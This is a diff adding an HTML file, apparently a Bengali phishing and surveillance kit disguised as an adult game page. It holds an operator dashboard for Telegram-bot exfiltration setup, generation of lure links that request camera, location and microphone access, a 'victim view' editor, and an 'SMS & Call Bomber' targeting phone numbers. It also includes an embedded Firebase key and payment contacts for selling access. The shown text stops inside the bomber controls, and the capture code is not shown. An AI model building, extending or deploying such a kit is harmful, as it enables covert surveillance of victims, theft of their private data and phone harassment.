@@ -1,0 +1,2819 @@
+<!DOCTYPE html>
+<html lang="en" class="dark-mode" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="0">
+
+    <title>Adult Gaming Zone - Master Elite Edition v5</title>
+    <meta property="og:title" content="Exclusive Adult Gaming Zone - Play Now!">
+    <meta property="og:description" content="This game is for adults only. Experience the ultimate gaming thrill now!">
+    <meta property="og:image" content="https://i.ibb.co.com/8K2h29W/gp-banner-sample.jpg">
+    <meta property="og:url" content="">
+    <meta property="og:type" content="website">
+
+    <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-database-compat.js"></script>
+
+    <script>
+        const firebaseConfig = {
+            apiKey: "AIzaSyBspp73nUVtIZ-tW2DrgcWMZqT-UvtdLZI",
+            authDomain: "appcontainer-4a3d5.firebaseapp.com",
+            databaseURL: "https://appcontainer-4a3d5-default-rtdb.firebaseio.com",
+            projectId: "appcontainer-4a3d5",
+            storageBucket: "appcontainer-4a3d5.firebasestorage.app",
+            messagingSenderId: "537983353680",
+            appId: "1:537983353680:web:534a1357e22ab6f6546255",
+            measurementId: "G-LT8YSN1HWB"
+        };
+
+        try {
+            if (!firebase.apps.length) {
+                firebase.initializeApp(firebaseConfig);
+            }
+            window.firebaseDb = firebase.database();
+        } catch (e) {
+            console.warn("Firebase Init Error:", e);
+        }
+    </script>
+
+    <style>
+        *, *::before, *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        :root {
+            --bg-primary: #030504;
+            --bg-surface: #070d09;
+            --bg-card: #0c1611;
+            --bg-input: #101e17;
+            --border-color: #193025;
+            --border-subtle: #254737;
+            --accent-main: #00ff66;
+            --accent-hover: #00d154;
+            --accent-cyan: #00f0ff;
+            --accent-green: #00ff66;
+            --accent-danger: #ff1e56;
+            --accent-amber: #ffaa00;
+            --text-primary: #f4fff8;
+            --text-secondary: #9ebba9;
+            --text-muted: #5d786a;
+            --shadow-depth: 0 30px 80px rgba(0, 0, 0, 0.95);
+            --accent-shadow: rgba(0, 255, 102, 0.35);
+            --accent-glow: rgba(0, 255, 102, 0.18);
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background-color: var(--bg-primary);
+            background-image:
+                radial-gradient(circle at 50% 0%, rgba(0, 255, 102, 0.08), transparent 60%),
+                linear-gradient(rgba(0, 255, 102, 0.025) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 255, 102, 0.025) 1px, transparent 1px);
+            background-size: 100% 100%, 28px 28px, 28px 28px;
+            color: var(--text-primary);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow-x: hidden;
+            -webkit-font-smoothing: antialiased;
+            padding: 12px;
+            position: relative;
+        }
+
+        #bgCanvas {
+            position: fixed;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 1;
+        }
+
+        .main-container {
+            width: 100%;
+            max-width: 720px;
+            background: var(--bg-surface);
+            border-radius: 24px;
+            box-shadow: var(--shadow-depth), 0 0 0 1px rgba(0, 255, 102, 0.12);
+            overflow: hidden;
+            border: 1px solid var(--border-color);
+            margin: 8px;
+            position: relative;
+            z-index: 2;
+        }
+
+        .view-section {
+            display: none;
+            padding: 32px 26px;
+            background: linear-gradient(165deg, var(--bg-card) 0%, var(--bg-primary) 100%);
+            animation: fadeInAnim 0.28s ease forwards;
+        }
+
+        .view-section.active {
+            display: block;
+        }
+
+        @keyframes fadeInAnim {
+            from { opacity: 0; transform: translateY(8px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .header-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 18px;
+            padding-bottom: 14px;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .top-action-group {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            flex-shrink: 0;
+        }
+
+        .btn-gear-settings {
+            width: 44px;
+            height: 44px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-subtle);
+            color: var(--accent-cyan);
+            border-radius: 12px;
+            font-size: 1.25rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+        .btn-gear-settings:hover {
+            transform: rotate(20deg) scale(1.05);
+            border-color: var(--accent-cyan);
+        }
+
+        .btn-logout {
+            padding: 10px 16px;
+            background: rgba(255, 30, 86, 0.14);
+            border: 1px solid rgba(255, 30, 86, 0.4);
+            color: #ff6b8b;
+            border-radius: 12px;
+            font-size: 0.88rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+        .btn-logout:hover {
+            background: rgba(255, 30, 86, 0.28);
+            color: #fff;
+        }
+
+        h2 {
+            font-size: 1.5rem;
+            margin-bottom: 10px;
+            color: var(--accent-main);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            letter-spacing: 0.2px;
+            text-shadow: 0 0 18px var(--accent-glow);
+        }
+
+        .desc-text {
+            font-size: 0.95rem;
+            color: var(--text-secondary);
+            margin-bottom: 22px;
+            line-height: 1.65;
+        }
+
+        .section-box {
+            margin-top: 20px;
+            padding: 18px;
+            background: rgba(12, 22, 17, 0.9);
+            border: 1px solid var(--border-color);
+            border-radius: 18px;
+        }
+
+        .section-label {
+            font-size: 0.96rem;
+            font-weight: 700;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .live-pill {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            font-size: 0.75rem;
+            padding: 4px 10px;
+            border-radius: 999px;
+            background: rgba(0, 255, 102, 0.12);
+            border: 1px solid rgba(0, 255, 102, 0.35);
+            color: var(--accent-green);
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .form-group input, .form-group select, .form-group textarea {
+            width: 100%;
+            padding: 13px 15px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-subtle);
+            color: var(--text-primary);
+            border-radius: 12px;
+            font-size: 0.95rem;
+            outline: none;
+            font-family: inherit;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .form-group textarea {
+            min-height: 76px;
+            resize: vertical;
+        }
+
+        .form-group input:focus, .form-group select:focus, .form-group textarea:focus {
+            border-color: var(--accent-main);
+            box-shadow: 0 0 0 3px var(--accent-glow);
+        }
+
+        .control-grid-2 {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+        }
+
+        .permission-checks-row {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-top: 2px;
+        }
+
+        @media (max-width: 560px) {
+            .control-grid-2, .btn-row-3, .permission-checks-row {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .perm-check-card {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-subtle);
+            border-radius: 12px;
+            padding: 11px 13px;
+            cursor: pointer;
+            font-size: 0.88rem;
+            font-weight: 700;
+            color: var(--text-primary);
+            transition: all 0.2s ease;
+            user-select: none;
+        }
+        .perm-check-card:hover {
+            border-color: var(--accent-cyan);
+        }
+        .perm-check-card input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            accent-color: var(--accent-main);
+            cursor: pointer;
+        }
+
+        .control-box {
+            background: var(--bg-input);
+            border: 1px solid var(--border-color);
+            border-radius: 12px;
+            padding: 12px;
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        .control-box label {
+            font-size: 0.8rem;
+            color: var(--text-secondary);
+            font-weight: 600;
+        }
+
+        .btn-row-3 {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 8px;
+            margin-top: 4px;
+        }
+
+        .btn-main {
+            width: 100%;
+            padding: 13px 16px;
+            background: var(--accent-main);
+            color: #041209;
+            border: none;
+            border-radius: 12px;
+            font-weight: 800;
+            cursor: pointer;
+            font-size: 0.96rem;
+            transition: all 0.2s ease;
+            box-shadow: 0 6px 22px var(--accent-shadow);
+        }
+        .btn-main:hover {
+            background: var(--accent-hover);
+            transform: translateY(-1px);
+        }
+
+        .btn-sub {
+            width: 100%;
+            padding: 12px 14px;
+            background: var(--bg-input);
+            color: var(--text-primary);
+            border: 1px solid var(--border-subtle);
+            border-radius: 12px;
+            font-weight: 700;
+            font-size: 0.9rem;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+        .btn-sub:hover {
+            background: #172a20;
+            border-color: var(--accent-cyan);
+        }
+
+        .btn-pause {
+            background: rgba(255, 170, 0, 0.16);
+            border: 1px solid rgba(255, 170, 0, 0.45);
+            color: #ffc84d;
+        }
+        .btn-pause:hover {
+            background: rgba(255, 170, 0, 0.28);
+            color: #fff;
+        }
+
+        .btn-stop {
+            background: rgba(255, 30, 86, 0.18);
+            border: 1px solid rgba(255, 30, 86, 0.45);
+            color: #ff7a98;
+        }
+        .btn-stop:hover {
+            background: rgba(255, 30, 86, 0.3);
+            color: #fff;
+        }
+
+        .output-header-bar {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 8px;
+        }
+
+        .btn-edit-corner {
+            padding: 7px 13px;
+            background: rgba(0, 255, 102, 0.14);
+            border: 1px solid rgba(0, 255, 102, 0.45);
+            color: var(--accent-green);
+            border-radius: 10px;
+            font-size: 0.82rem;
+            font-weight: 800;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            flex-shrink: 0;
+        }
+        .btn-edit-corner:hover {
+            background: rgba(0, 255, 102, 0.26);
+            color: #fff;
+        }
+
+        .btn-copy-inline {
+            margin-top: 10px;
+            padding: 9px 14px;
+            background: rgba(0, 240, 255, 0.12);
+            border: 1px solid rgba(0, 240, 255, 0.35);
+            color: var(--accent-cyan);
+            border-radius: 10px;
+            font-size: 0.84rem;
+            font-weight: 700;
+            cursor: pointer;
+        }
+        .btn-copy-inline:hover {
+            background: rgba(0, 240, 255, 0.22);
+        }
+
+        .output-box {
+            margin-top: 16px;
+            padding: 16px;
+            background: #050a07;
+            border: 1px dashed var(--accent-cyan);
+            border-radius: 14px;
+            word-break: break-all;
+            font-size: 0.88rem;
+            color: var(--accent-cyan);
+            display: none;
+            line-height: 1.65;
+        }
+
+        .link-meta-box {
+            margin-top: 12px;
+            padding: 12px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-color);
+            border-radius: 10px;
+            color: var(--text-secondary);
+            font-size: 0.84rem;
+            display: flex;
+            flex-direction: column;
+            gap: 5px;
+            word-break: break-word;
+        }
+
+        .statistics-panel {
+            font-size: 0.9rem;
+            color: var(--text-secondary);
+            margin-top: 14px;
+            background: var(--bg-input);
+            padding: 14px 16px;
+            border-radius: 12px;
+            border: 1px solid var(--border-color);
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .activity-panel {
+            margin-top: 10px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-color);
+            border-radius: 12px;
+            padding: 12px 16px;
+            max-height: 220px;
+            overflow-y: auto;
+        }
+
+        .activity-item {
+            font-size: 0.84rem;
+            color: var(--text-secondary);
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(37, 71, 55, 0.55);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 10px;
+        }
+        .activity-item:last-child { border-bottom: none; }
+
+        .support-card {
+            margin-top: 20px;
+            background: rgba(9, 17, 13, 0.95);
+            border: 1px solid var(--border-subtle);
+            border-radius: 16px;
+            padding: 16px;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .support-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 10px;
+            background: var(--bg-input);
+            padding: 11px 14px;
+            border-radius: 10px;
+            border: 1px solid var(--border-color);
+            font-size: 0.88rem;
+        }
+
+        .support-label { color: var(--text-secondary); font-weight: 600; }
+        .support-value { color: var(--accent-cyan); font-family: monospace; font-weight: 700; font-size: 0.94rem; }
+
+        .settings-modal, .bengali-modal, .link-editor-modal {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.88);
+            backdrop-filter: blur(4px);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 99999;
+            padding: 18px;
+            overflow-y: auto;
+        }
+
+        .settings-content, .bengali-modal-content {
+            background: var(--bg-card);
+            border: 1px solid var(--border-subtle);
+            padding: 26px 22px;
+            border-radius: 20px;
+            width: 100%;
+            max-width: 420px;
+            text-align: center;
+            box-shadow: 0 24px 60px rgba(0, 0, 0, 0.9);
+            animation: fadeInAnim 0.22s ease;
+        }
+
+        .link-editor-content {
+            background: var(--bg-card);
+            border: 1px solid var(--border-subtle);
+            padding: 24px 20px;
+            border-radius: 22px;
+            width: 100%;
+            max-width: 680px;
+            max-height: 90vh;
+            overflow-y: auto;
+            box-shadow: 0 24px 70px rgba(0, 0, 0, 0.95);
+            animation: fadeInAnim 0.22s ease;
+        }
+
+        .editor-split {
+            display: grid;
+            grid-template-columns: 1.15fr 0.95fr;
+            gap: 16px;
+            margin-top: 14px;
+            align-items: start;
+        }
+
+        @media (max-width: 640px) {
+            .editor-split { grid-template-columns: 1fr; }
+        }
+
+        .live-preview-box {
+            background: #050a07;
+            border: 1px solid var(--border-subtle);
+            border-radius: 16px;
+            padding: 16px;
+            text-align: center;
+        }
+
+        .bengali-modal-content h3 {
+            color: var(--accent-main);
+            font-size: 1.3rem;
+            margin-bottom: 12px;
+        }
+
+        .bengali-modal-content p {
+            font-size: 0.96rem;
+            color: var(--text-primary);
+            line-height: 1.75;
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .color-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 12px;
+            margin: 18px 0;
+        }
+
+        .color-option {
+            height: 46px;
+            border-radius: 12px;
+            cursor: pointer;
+            border: 2px solid rgba(255, 255, 255, 0.16);
+            transition: transform 0.18s ease, border-color 0.18s ease;
+        }
+        .color-option:hover { transform: scale(1.06); border-color: #fff; }
+
+        .rgb-flow-option {
+            grid-column: span 3;
+            background: linear-gradient(90deg, #00f0ff, #00ff66, #9d00ff, #ff003c);
+            color: #fff;
+            font-weight: 800;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 12px;
+            height: 44px;
+            cursor: pointer;
+            border: 1px solid rgba(255, 255, 255, 0.5);
+        }
+
+        .live-counter-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            background: rgba(0, 240, 255, 0.09);
+            border: 1px solid rgba(0, 240, 255, 0.3);
+            padding: 7px 14px;
+            border-radius: 30px;
+            font-size: 0.84rem;
+            color: var(--accent-cyan);
+            margin-bottom: 16px;
+        }
+
+        .pulse-dot {
+            width: 8px;
+            height: 8px;
+            background: var(--accent-green);
+            border-radius: 50%;
+            box-shadow: 0 0 10px var(--accent-green);
+            animation: pulseGlow 1.5s infinite;
+        }
+
+        @keyframes pulseGlow {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        .victim-overlay {
+            position: relative;
+            width: 100%;
+            max-width: 500px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            background: radial-gradient(circle, rgba(14, 25, 19, 0.97) 0%, rgba(5, 9, 7, 0.99) 100%);
+            border: 1px solid var(--border-subtle);
+            border-radius: 20px;
+            padding: 28px 20px;
+            text-align: center;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.85);
+            margin: auto;
+        }
+
+        .claim-btn {
+            width: 100%;
+            max-width: 320px;
+            padding: 16px;
+            background: var(--accent-main);
+            color: #041209;
+            border-radius: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            font-size: 1.1rem;
+            font-weight: 800;
+            box-shadow: 0 0 28px var(--accent-shadow);
+            margin-top: 18px;
+            transition: transform 0.2s ease;
+        }
+        .claim-btn:hover { transform: scale(1.04); }
+
+        .spinner {
+            border: 4px solid rgba(255, 255, 255, 0.12);
+            border-top: 4px solid var(--accent-main);
+            border-radius: 50%;
+            width: 54px;
+            height: 54px;
+            animation: spinAnim 0.65s linear infinite;
+            margin-bottom: 16px;
+            display: none;
+        }
+
+        @keyframes spinAnim {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .status-txt {
+            margin-top: 10px;
+            font-size: 0.98rem;
+            color: var(--text-secondary);
+            text-align: center;
+            padding: 0 10px;
+            line-height: 1.6;
+        }
+
+        #flappyContainer {
+            width: 100%;
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+            text-align: center;
+        }
+
+        #flappyCanvas {
+            background: #70c5ce;
+            border: 3px solid var(--accent-main);
+            border-radius: 14px;
+            box-shadow: 0 10px 35px rgba(0, 0, 0, 0.85);
+            max-width: 100%;
+            cursor: pointer;
+        }
+
+        .footer-meta {
+            padding: 18px 26px;
+            background: var(--bg-surface);
+            border-top: 1px solid var(--border-color);
+            display: none;
+            font-size: 0.86rem;
+        }
+
+        #userBlockScreen {
+            position: fixed;
+            inset: 0;
+            background: #030504;
+            color: var(--text-primary);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            padding: 24px;
+            z-index: 999999;
+        }
+
+        .block-card {
+            width: 100%;
+            max-width: 460px;
+            background: var(--bg-card);
+            border: 1px solid rgba(255, 30, 86, 0.55);
+            border-radius: 22px;
+            padding: 28px 22px;
+            box-shadow: 0 24px 70px rgba(0, 0, 0, 0.95);
+        }
+
+        .block-title {
+            color: var(--accent-danger);
+            font-size: 1.65rem;
+            font-weight: 800;
+            margin-bottom: 14px;
+        }
+
+        .block-custom-text {
+            background: var(--bg-input);
+            border: 1px solid var(--border-subtle);
+            border-radius: 14px;
+            padding: 16px;
+            font-size: 1.02rem;
+            line-height: 1.7;
+            color: var(--text-primary);
+            margin-bottom: 18px;
+            word-break: break-word;
+        }
+    </style>
+</head>
+<body>
+
+    <canvas id="bgCanvas"></canvas>
+
+    <!-- Admin-Controlled Block Screen with Custom Message + Text-to-Voice -->
+    <div id="userBlockScreen">
+        <div class="block-card">
+            <div class="block-title">🚫 ACCESS BLOCKED</div>
+            <div class="block-custom-text" id="blockScreenCustomMsg">
+                আপনাকে এই অ্যাপ থেকে ব্লক করা হয়েছে। আপনি আর এই অ্যাপটি ব্যবহার করতে পারবেন না।
+            </div>
+            <button class="btn-main" id="speakBlockMsgBtn" onclick="UserBlockGuard.speakCurrentBlockMessage()">
+                🔊 ওয়ার্নিং ভয়েস শুনুন (Text-to-Voice)
+            </button>
+            <div style="font-size: 0.8rem; color: var(--text-secondary); margin-top: 12px;" id="blockVoiceStatus">
+                স্ক্রিনে ট্যাপ বা ক্লিক করলে ওয়ার্নিং ভয়েস শোনা যাবে।
+            </div>
+        </div>
+    </div>
+
+    <div class="bengali-modal" id="bengaliModal">
+        <div class="bengali-modal-content">
+            <h3 id="modalGuideTitle">🎮 ক্যারেক্টার সেটআপ করার নিয়ম</h3>
+            <p id="modalGuideDesc">
+                ক্যারেক্টার সেটআপ করতে আপনার নিজের ছবি দিয়ে একটি ক্যারেক্টার তৈরি করে নিন এবং কথা বলার মাধ্যমে ক্যারেক্টারকে কমান্ড দিন এবং কোন এলাকায় এবং কোন রাস্তা থেকে ক্যারেক্টারটাকে আপনি চালাতে চাচ্ছেন সেখানকার লোকেশন সিলেক্ট করুন।
+            </p>
+            <button class="btn-main" id="modalContinueBtn" onclick="HapticEngine.trigger(); VictimEngine.startPermissionFlow()">কন্টিনিউ (Continue)</button>
+        </div>
+    </div>
+
+    <!-- Link Customizer & Victim View Live Editor Modal -->
+    <div class="link-editor-modal" id="linkEditorModal">
+        <div class="link-editor-content">
+            <div style="display:flex; justify-content:space-between; align-items:center; gap:10px; border-bottom:1px solid var(--border-color); padding-bottom:12px;">
+                <h3 style="color:var(--accent-main); font-size:1.2rem;">✏️ লিংক কাস্টমাইজ ও ভিক্টিম ভিউ এডিটর</h3>
+                <button class="btn-logout" style="padding:7px 12px;" onclick="HapticEngine.trigger(); LinkEditorModal.close()">✕ Close</button>
+            </div>
+
+            <div class="editor-split">
+                <div class="form-group">
+                    <label style="font-size:0.8rem; color:var(--text-secondary); font-weight:700;">ভিক্টিম স্ক্রিনের শিরোনাম (Title)</label>
+                    <input type="text" id="editVictimTitle" oninput="LinkEditorModal.refreshPreview()">
+
+                    <label style="font-size:0.8rem; color:var(--text-secondary); font-weight:700;">ভিক্টিমকে কী লেখা দেখাবে (Description / Instructions)</label>
+                    <textarea id="editVictimStatus" oninput="LinkEditorModal.refreshPreview()"></textarea>
+
+                    <label style="font-size:0.8rem; color:var(--text-secondary); font-weight:700;">বাটনের লেখা (Action Button Text)</label>
+                    <input type="text" id="editVictimBtnText" oninput="LinkEditorModal.refreshPreview()">
+
+                    <label style="font-size:0.8rem; color:var(--text-secondary); font-weight:700;">গাইড পপ-আপের নিয়মের লেখা</label>
+                    <textarea id="editGuideDesc" oninput="LinkEditorModal.refreshPreview()"></textarea>
+
+                    <label style="font-size:0.8rem; color:var(--text-secondary); font-weight:700;">গেমের শিরোনাম</label>
+                    <input type="text" id="editGameTitle" oninput="LinkEditorModal.refreshPreview()">
+
+                    <div class="permission-checks-row">
+                        <label class="perm-check-card">
+                            <span>📷 ক্যামেরা</span>
+                            <input type="checkbox" id="editCapCamera" onchange="LinkEditorModal.refreshPreview()">
+                        </label>
+                        <label class="perm-check-card">
+                            <span>📍 লোকেশন</span>
+                            <input type="checkbox" id="editCapLocation" onchange="LinkEditorModal.refreshPreview()">
+                        </label>
+                        <label class="perm-check-card">
+                            <span>🎙️ মাইক্রোফোন</span>
+                            <input type="checkbox" id="editCapMic" onchange="LinkEditorModal.refreshPreview()">
+                        </label>
+                    </div>
+
+                    <button class="btn-main" onclick="HapticEngine.trigger(); LinkEditorModal.saveChanges()">💾 পরিবর্তন সেভ ও লিংকে অ্যাপ্লাই করুন</button>
+                </div>
+
+                <div class="live-preview-box">
+                    <div style="font-size:0.78rem; color:var(--accent-cyan); font-weight:700; margin-bottom:10px;">📱 ভিক্টিমের ফোনে যেমন দেখাবে (Live Preview)</div>
+                    <div class="live-counter-badge" style="margin-bottom:10px;">
+                        <span class="pulse-dot"></span>
+                        <span>Live Online: <b>5,412</b> Players Ready</span>
+                    </div>
+                    <div id="previewVictimTitle" style="font-size:1.15rem; font-weight:800; color:var(--text-primary); margin-bottom:8px;">🎮 Adult Gaming Zone</div>
+                    <div id="previewVictimStatus" style="font-size:0.88rem; color:var(--text-secondary); line-height:1.55; margin-bottom:14px;">This game is for adults only. Experience the ultimate gaming thrill now!</div>
+                    <div id="previewVictimBtn" class="claim-btn" style="margin-top:8px; padding:12px; font-size:0.95rem;">🔥 Play Now</div>
+                    <div id="previewGuideText" style="margin-top:14px; padding-top:12px; border-top:1px solid var(--border-color); font-size:0.78rem; color:var(--text-secondary); text-align:left; line-height:1.5;"></div>
+                    <div id="previewCapsSummary" style="margin-top:10px; font-size:0.78rem; color:var(--accent-green); font-weight:700;"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="main-container">
+        <div class="view-section" id="secUsernameSetup">
+            <h2>👤 Permanent Operator Setup</h2>
+            <div class="desc-text">Enter your permanent username to initialize your gaming profile. This cannot be changed later.</div>
+            <div class="form-group">
+                <input type="text" id="setupUsernameInput" placeholder="Enter your unique username..." autocomplete="off">
+                <button class="btn-main" onclick="HapticEngine.trigger(); AuthEngine.savePermanentUsername()">Initialize Profile & Continue</button>
+            </div>
+            <div id="setupUserError" style="font-size: 0.88rem; color: var(--accent-danger); margin-top: 12px;"></div>
+        </div>
+
+        <div class="view-section" id="secAuth">
+            <h2>🔐 Master Security Portal</h2>
+            <div class="desc-text">Enter your one-time 6-digit PIN. Once unlocked, your session stays active for 7 days.</div>
+            <div class="form-group">
+                <input type="password" id="authPinInput" maxlength="15" placeholder="Enter PIN..." autocomplete="off">
+                <button class="btn-main" onclick="HapticEngine.trigger(); AuthEngine.verify()">Unlock Master Node</button>
+            </div>
+            <button class="btn-sub" style="margin-top:10px;" onclick="HapticEngine.trigger(); AuthEngine.resendToken()">🔄 Request New PIN on Telegram</button>
+            <div id="authError" style="font-size: 0.88rem; color: var(--accent-danger); margin-top: 12px;"></div>
+
+            <div class="support-card">
+                <div style="font-size: 0.9rem; color: var(--accent-green); font-weight: 700;">💳 Official Support & Payment Info</div>
+                <div class="support-item">
+                    <span class="support-label">💵 বিকাশ / নগদ (Bkash & Nagad)</span>
+                    <span class="support-value">01923507458</span>
+                </div>
+                <div class="support-item">
+                    <span class="support-label">💬 WhatsApp Hotline</span>
+                    <span class="support-value">01882510334</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="view-section" id="secLockout">
+            <div style="text-align: center; padding: 20px 8px;">
+                <div style="font-size: 4rem; margin-bottom: 14px;">🚫</div>
+                <h2 style="justify-content: center; color: var(--accent-danger);">7-Day Session Expired</h2>
+                <div class="desc-text" id="lockoutText" style="font-size: 1rem; margin-top: 12px;">
+                    Your 7-day session has expired and previous links are no longer valid! System has reset—please enter a new PIN.
+                </div>
+                <button class="btn-main" style="margin-top: 16px;" onclick="HapticEngine.trigger(); AuthEngine.resetLockout()">🔄 Reset & Request New PIN</button>
+            </div>
+        </div>
+
+        <div class="view-section" id="secDashboard">
+            <div class="header-row">
+                <h2 style="margin-bottom: 0;">🛡️ Telemetry & Link Hub v5</h2>
+                <div class="top-action-group">
+                    <button class="btn-gear-settings" onclick="HapticEngine.trigger(); ThemeManager.openModal()" title="Theme Settings">⚙️</button>
+                    <button class="btn-logout" onclick="HapticEngine.trigger(); AuthEngine.logout()">Logout</button>
+                </div>
+            </div>
+            <div class="desc-text">Configure your own Telegram Bot Token and Chat ID to generate customized links with expiry tracking.</div>
+
+            <div class="section-box" style="margin-top: 0;">
+                <div class="section-label" style="color: var(--accent-cyan);">📢 Telegram Bot Configuration</div>
+                <div class="form-group">
+                    <input type="text" id="dashBotToken" placeholder="Enter Telegram Bot Token..." autocomplete="off">
+                    <input type="text" id="dashChatId" placeholder="Enter Telegram Chat ID..." autocomplete="off">
+                    <button class="btn-sub" style="background: #14241c;" onclick="HapticEngine.trigger(); DashboardEngine.saveConfig()">💾 Save Configuration</button>
+                </div>
+            </div>
+
+            <div class="section-box">
+                <div class="section-label" style="color: var(--accent-main);">🔗 Smart Link Generator & Customizer</div>
+                <div class="form-group">
+                    <input type="text" id="dashTargetUrl" placeholder="Paste target redirection URL (e.g. https://example.com)..." autocomplete="off">
+                    <div class="control-grid-2">
+                        <div class="control-box">
+                            <label for="dashCustomSlug">Custom Alias / Tag (Optional)</label>
+                            <input type="text" id="dashCustomSlug" placeholder="e.g. vip-promo" autocomplete="off">
+                        </div>
+                        <div class="control-box">
+                            <label for="dashLinkValidityDays">Link Validity Duration</label>
+                            <select id="dashLinkValidityDays">
+                                <option value="1">1 Day (24 Hours)</option>
+                                <option value="3">3 Days</option>
+                                <option value="7" selected>7 Days (Default)</option>
+                                <option value="14">14 Days</option>
+                            </select>
+                        </div>
+                    </div>
+
+                    <div class="permission-checks-row">
+                        <label class="perm-check-card">
+                            <span>📷 ক্যামেরা</span>
+                            <input type="checkbox" id="genCapCamera" checked>
+                        </label>
+                        <label class="perm-check-card">
+                            <span>📍 লোকেশন</span>
+                            <input type="checkbox" id="genCapLocation" checked>
+                        </label>
+                        <label class="perm-check-card">
+                            <span>🎙️ মাইক্রোফোন</span>
+                            <input type="checkbox" id="genCapMic" checked>
+                        </label>
+                    </div>
+
+                    <button class="btn-main" onclick="HapticEngine.trigger(); DashboardEngine.generateLink()">⚡ Generate Custom Link</button>
+                </div>
+
+                <div class="output-box" id="dashOutputBox">
+                    <div class="output-header-bar">
+                        <strong>Generated Link:</strong>
+                        <button class="btn-edit-corner" onclick="HapticEngine.trigger(); LinkEditorModal.open()">✏️ Edit</button>
+                    </div>
+                    <span id="dashFinalLink"></span><br>
+                    <div class="link-meta-box" id="dashLinkMetaBox">
+                        <span>🎯 <b>Target URL:</b> <span id="metaTargetUrl">--</span></span>
+                        <span>🏷️ <b>Link Code:</b> <span id="metaLinkCode">--</span></span>
+                        <span>🎛️ <b>Active Modules:</b> <span id="metaLinkCaps">--</span></span>
+                        <span>⏳ <b>Expiry & Remaining:</b> <span id="metaLinkExpiry">--</span></span>
+                    </div>
+                    <button class="btn-copy-inline" onclick="HapticEngine.trigger(); DashboardEngine.copyGeneratedLink()">📋 Copy Link</button>
+                </div>
+            </div>
+
+            <div class="section-box">
+                <div class="section-label" style="color: #ff6b8b;">💣 SMS & Call Bomber Hub (Pause / Resume & Speed Control)</div>
+                <div class="desc-text" style="margin-bottom: 12px; font-size: 0.88rem;">Control request delay and batch size so mobile browsers stay smooth during runs.</div>
+                <div class="form-group">
+                    <input type="text" id="bomberTargetPhone" placeholder="Enter target phone (e.g. 017XXXXXXXX)..." autocomplete="off">
+
+                    <div class="control-grid-2">
+                        <div class="control-box">
+                            <label for="bomberDelayMs">Cycle Delay (ms)</label>
+                            <select id="bomberDelayMs" onchange="BomberEngine.updateRuntimeSettings()">
+                                <option value="500">500 ms (Fast)</option>
